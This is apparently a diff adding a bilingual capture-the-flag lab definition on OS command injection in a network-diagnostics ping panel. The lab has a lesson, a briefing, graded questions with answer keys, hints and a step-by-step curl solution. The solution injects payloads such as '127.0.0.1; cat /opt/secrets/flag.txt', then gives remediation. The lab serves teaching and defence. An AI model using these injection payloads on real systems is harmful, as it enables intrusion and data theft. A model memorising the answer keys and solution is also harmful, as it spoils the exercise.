@@ -1,0 +1,253 @@
+id: rt05-chain
+path: redteam
+area: redteam
+level: medio
+score: 6
+order: 5
+tags: [command-injection, rce, web-to-shell, redteam]
+guides: [web-recon, metodo, report]
+cwes: [78]
+title: {it: "RT05 · Dalla ricognizione alla RCE", en: "RT05 · From recon to RCE"}
+summary:
+  it: "Capstone: un pannello di diagnostica di rete passa l'input a una shell. Trovi l'endpoint, inietti un comando e recuperi la flag fuori dalla web root."
+  en: "Capstone: a network diagnostics panel passes input to a shell. Find the endpoint, inject a command and loot the flag outside the web root."
+lesson:
+  it: |
+    ## Capstone: ricognizione → RCE → loot
+    Questo laboratorio chiude il percorso red team mettendo in fila le tre fasi che hai
+    praticato finora, ma su una **sola vulnerabilita' che porta a esecuzione di comandi**.
+
+    ### 1. Ricognizione
+    Un host, una porta (80), un'app web. Enumera le **rotte**: la home linka gli strumenti
+    disponibili. Qui c'e' un pannello di "diagnostica di rete" con una funzione di **ping**.
+    L'endpoint intenzionale e' uno solo: `GET /ping?host=<h>`.
+
+    ### 2. OS command injection (CWE-78)
+    Il ping e' comodo da scrivere in modo pericoloso: il server costruisce la riga di comando
+    **concatenando** il tuo input e la passa a una shell, tipo:
+    ```python
+    subprocess.getoutput("ping -c 1 -W 1 " + host)   # host arriva dall'utente
+    ```
+    La shell interpreta alcuni caratteri come **separatori di comando**, quindi l'input non
+    resta un semplice argomento di `ping`: diventa codice.
+    - `;` esegue il comando successivo (`127.0.0.1; id`);
+    - `&&` lo esegue se il primo riesce; `|` manda l'output a un altro comando;
+    - `$(...)` e i backtick eseguono una sotto-shell e ne inseriscono l'output.
+
+    Il risultato del comando iniettato torna **nel corpo della risposta HTTP**: hai una RCE
+    e ne vedi subito l'output. Il comando gira con l'utente del servizio web (`web`).
+
+    ### 3. Loot
+    La flag non e' servita da nessuna rotta e non sta nella web root: e' un file su disco
+    (`/opt/secrets/flag.txt`) leggibile dall'utente `web`. L'unico modo per raggiungerla e'
+    **eseguire un comando** come `web` — cioe' proprio l'iniezione: `; cat /opt/secrets/flag.txt`.
+
+    Una vulnerabilita', tre passi: la trovi, la confermi, la usi per leggere il segreto.
+  en: |
+    ## Capstone: recon → RCE → loot
+    This lab closes the red team path by lining up the three phases you have practised so
+    far, all on a **single vulnerability that leads to command execution**.
+
+    ### 1. Recon
+    One host, one port (80), one web app. Enumerate the **routes**: the home page links the
+    available tools. Here there is a "network diagnostics" panel with a **ping** function.
+    The one intended endpoint is `GET /ping?host=<h>`.
+
+    ### 2. OS command injection (CWE-78)
+    Ping is easy to write dangerously: the server builds the command line by **concatenating**
+    your input and hands it to a shell, like:
+    ```python
+    subprocess.getoutput("ping -c 1 -W 1 " + host)   # host comes from the user
+    ```
+    The shell reads some characters as **command separators**, so your input is not just an
+    argument to `ping` any more: it becomes code.
+    - `;` runs the next command (`127.0.0.1; id`);
+    - `&&` runs it if the first succeeds; `|` pipes the output to another command;
+    - `$(...)` and backticks run a sub-shell and insert its output.
+
+    The injected command's result comes back **in the HTTP response body**: you have RCE and
+    see its output immediately. The command runs as the web service user (`web`).
+
+    ### 3. Loot
+    The flag is served by no route and is not in the web root: it is a file on disk
+    (`/opt/secrets/flag.txt`) readable by the `web` user. The only way to reach it is to
+    **run a command** as `web` — exactly the injection: `; cat /opt/secrets/flag.txt`.
+
+    One vulnerability, three steps: find it, confirm it, use it to read the secret.
+briefing:
+  it: |
+    **Scenario.** *Meridian Logistics* ti ha autorizzato a testare il suo host interno
+    **10.66.75.10**. Lo scope e' la rete **10.66.75.0/24**. Non hai credenziali: parti dalla
+    ricognizione.
+
+    Sull'host gira **solo un'applicazione web** sulla porta 80: un pannello di **diagnostica
+    di rete** usato dagli operatori per verificare la raggiungibilita' degli host. Una delle
+    sue funzioni esegue un comando di sistema a partire da quello che scrivi tu.
+
+    **Obiettivo.** Enumera le funzioni del pannello, individua l'endpoint vulnerabile e
+    ottieni l'**esecuzione di comandi** sul server. Usala per recuperare la **flag** (formato
+    `ACADEMY{...}`), che si trova in un file **fuori dalla web root** leggibile solo eseguendo
+    un comando come utente del servizio. Rispondi poi alle domande e, nel report, spiega
+    **come si corregge** il difetto.
+  en: |
+    **Scenario.** *Meridian Logistics* authorised you to test its internal host
+    **10.66.75.10**. Scope is the **10.66.75.0/24** network. You have no credentials: start
+    from recon.
+
+    The host runs **only one web application** on port 80: a **network diagnostics** panel
+    operators use to check host reachability. One of its functions runs a system command built
+    from what you type.
+
+    **Goal.** Enumerate the panel's functions, find the vulnerable endpoint and get **command
+    execution** on the server. Use it to recover the **flag** (format `ACADEMY{...}`), which
+    lives in a file **outside the web root**, readable only by running a command as the service
+    user. Then answer the questions and, in your report, explain **how to fix** the flaw.
+networks:
+  - {name: lan, subnet: 10.66.75.0/24, attacker: true}
+hosts:
+  - name: web
+    build: app
+    hostname: netdiag
+    ips: {lan: 10.66.75.10}
+    mem_mb: 96
+    cpus: 0.5
+flags:
+  - id: rce
+    title: {it: "Esecuzione comandi → segreto", en: "Command execution → secret"}
+    points: 50
+    host: web
+    path: /opt/secrets/flag.txt
+    owner: web:web
+    mode: "0640"
+questions:
+  - id: classe
+    points: 10
+    prompt: {it: "Di quale classe di vulnerabilita' si tratta?", en: "Which vulnerability class is this?"}
+    answers: ["re:command.?inject|os.?command|rce|iniezione.?comand"]
+    placeholder: "..."
+  - id: tecnica
+    points: 10
+    prompt: {it: "Quale carattere/tecnica hai usato per aggiungere un tuo comando nel campo host?", en: "Which metacharacter/technique did you use to append your own command in the host field?"}
+    answers: ["re:;|&&|\\||backtick|subshell|shell.?metachar"]
+    placeholder: "..."
+  - id: posizione
+    points: 10
+    prompt: {it: "Dove si trovava la flag (perche' serviva per forza la RCE)?", en: "Where was the flag (why did it require the RCE)?"}
+    answers: ["re:/opt/secrets|outside.?web|non.?served|fuori.?dalla.?web"]
+    placeholder: "/percorso/file"
+hints:
+  - cost: 5
+    text: {it: "Lo strumento di ping del pannello esegue un comando di sistema con dentro il tuo input. Apri `/ping` e guarda cosa scrive: `ping -c 1 -W 1 <host>`.", en: "The panel's ping tool runs a system command that includes your input. Open `/ping` and look at what it runs: `ping -c 1 -W 1 <host>`."}
+  - cost: 5
+    text: {it: "Quel comando passa per una shell: inietta un `;` per eseguire un tuo comando. Prova `host=127.0.0.1; id` e controlla l'output per `uid=...`.", en: "That command goes through a shell: inject a `;` to run your own command. Try `host=127.0.0.1; id` and check the output for `uid=...`."}
+  - cost: 15
+    text: {it: "Soluzione: la flag e' un file fuori dalla web root, `/opt/secrets/flag.txt`, leggibile dall'utente `web`. Leggila con l'iniezione: `host=127.0.0.1; cat /opt/secrets/flag.txt`.", en: "Solution: the flag is a file outside the web root, `/opt/secrets/flag.txt`, readable by the `web` user. Read it with the injection: `host=127.0.0.1; cat /opt/secrets/flag.txt`."}
+
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.75.10          # un host, solo porta 80 (HTTP)
+    curl -s http://10.66.75.10/   # la home linka gli strumenti del pannello
+    ```
+    La home di *NetDiag* linka un unico strumento: il **test di raggiungibilita'** in
+    `/ping`. Aprilo:
+    ```
+    curl -s 'http://10.66.75.10/ping?host=10.66.75.10'
+    ```
+    La pagina dichiara cosa esegue: `ping -c 1 -W 1 <host>`, e l'output del ping torna nel
+    corpo della risposta. Se l'input finisce **cosi' com'e'** in una riga di comando, il
+    campo `host` e' il candidato per la command injection.
+
+    ## 2. Conferma della command injection (CWE-78)
+    Il campo `host` viene **concatenato** nel comando e passato a una shell. Iniettando un
+    `;` aggiungi un comando tutto tuo. Ricordati di **url-encodare** `;` e gli spazi:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; id' http://10.66.75.10/ping
+    ```
+    Nell'output compare `uid=... (web)`: l'esecuzione di comandi funziona e il servizio gira
+    come utente **web**. Sonda l'host per orientarti:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; id; pwd; ls -la /opt/secrets' http://10.66.75.10/ping
+    ```
+    Vedi `/opt/secrets/flag.txt`, di proprieta' `web:web` (mode 0640): non e' servito da
+    nessuna rotta, ma l'utente `web` puo' leggerlo.
+
+    ## 3. Loot: leggi la flag via RCE
+    La flag sta **fuori dalla web root** e nessuna rotta la serve: l'unico modo per leggerla
+    e' eseguire un comando come `web`, cioe' l'iniezione stessa:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; cat /opt/secrets/flag.txt' http://10.66.75.10/ping
+    ```
+    La risposta contiene la flag `ACADEMY{...}`. Catena completa: **ricognizione → RCE → loot**.
+
+    ## Rimedi (il cuore del laboratorio)
+    La lezione non e' "si puo' bucare", ma **come si evita**:
+    - **Non costruire mai stringhe di shell dall'input.** Il difetto e' la concatenazione
+      passata a una shell (`getoutput`, `os.system`, `subprocess(..., shell=True)`).
+    - **Usa un array di argomenti in stile execve, senza shell:**
+      ```python
+      subprocess.run(["ping", "-c", "1", "-W", "1", host],
+                     capture_output=True, text=True, timeout=8)   # niente shell=True
+      ```
+      Cosi' `host` resta **un argomento**, non puo' diventare un secondo comando.
+    - **Valida/allow-list l'host:** accetta solo IP o hostname validi
+      (es. regex `^[A-Za-z0-9.\-]+$`), rifiuta tutto il resto.
+    - **Privilegi minimi:** fai girare il servizio come utente non privilegiato (gia' `web`)
+      e non dargli accesso a file che non gli servono.
+    - **Permessi minimi sui file:** i segreti fuori dalla web root, con permessi stretti e
+      letti solo dal processo che ne ha davvero bisogno.
+    - **Ruota** il segreto esposto: una volta letto tramite RCE, va considerato compromesso.
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.75.10          # one host, port 80 only (HTTP)
+    curl -s http://10.66.75.10/   # the home page links the panel's tools
+    ```
+    The *NetDiag* home links a single tool: the **reachability test** at `/ping`. Open it:
+    ```
+    curl -s 'http://10.66.75.10/ping?host=10.66.75.10'
+    ```
+    The page states what it runs: `ping -c 1 -W 1 <host>`, and the ping output comes back in
+    the response body. If the input lands **verbatim** in a command line, the `host` field is
+    the command-injection candidate.
+
+    ## 2. Confirm the command injection (CWE-78)
+    The `host` field is **concatenated** into the command and handed to a shell. By injecting
+    a `;` you append a command of your own. Remember to **url-encode** `;` and the spaces:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; id' http://10.66.75.10/ping
+    ```
+    The output shows `uid=... (web)`: command execution works and the service runs as the
+    **web** user. Probe the host to get your bearings:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; id; pwd; ls -la /opt/secrets' http://10.66.75.10/ping
+    ```
+    You see `/opt/secrets/flag.txt`, owned `web:web` (mode 0640): it is served by no route,
+    but the `web` user can read it.
+
+    ## 3. Loot: read the flag via RCE
+    The flag is **outside the web root** and no route serves it: the only way to read it is to
+    run a command as `web`, i.e. the injection itself:
+    ```
+    curl -s -G --data-urlencode 'host=127.0.0.1; cat /opt/secrets/flag.txt' http://10.66.75.10/ping
+    ```
+    The response contains the flag `ACADEMY{...}`. Full chain: **recon → RCE → loot**.
+
+    ## Remediation (the core message)
+    The lesson is not "it can be popped" but **how to prevent it**:
+    - **Never build shell strings from input.** The flaw is the concatenation handed to a
+      shell (`getoutput`, `os.system`, `subprocess(..., shell=True)`).
+    - **Use an execve-style argument array, without a shell:**
+      ```python
+      subprocess.run(["ping", "-c", "1", "-W", "1", host],
+                     capture_output=True, text=True, timeout=8)   # no shell=True
+      ```
+      Now `host` stays **one argument**; it cannot become a second command.
+    - **Validate / allow-list the host:** accept only valid IPs or hostnames
+      (e.g. regex `^[A-Za-z0-9.\-]+$`) and reject everything else.
+    - **Least privilege:** run the service as an unprivileged user (already `web`) and do not
+      grant it access to files it does not need.
+    - **Least file permissions:** keep secrets outside the web root, with tight permissions,
+      read only by the process that truly needs them.
+    - **Rotate** the exposed secret: once read through RCE it must be treated as compromised.
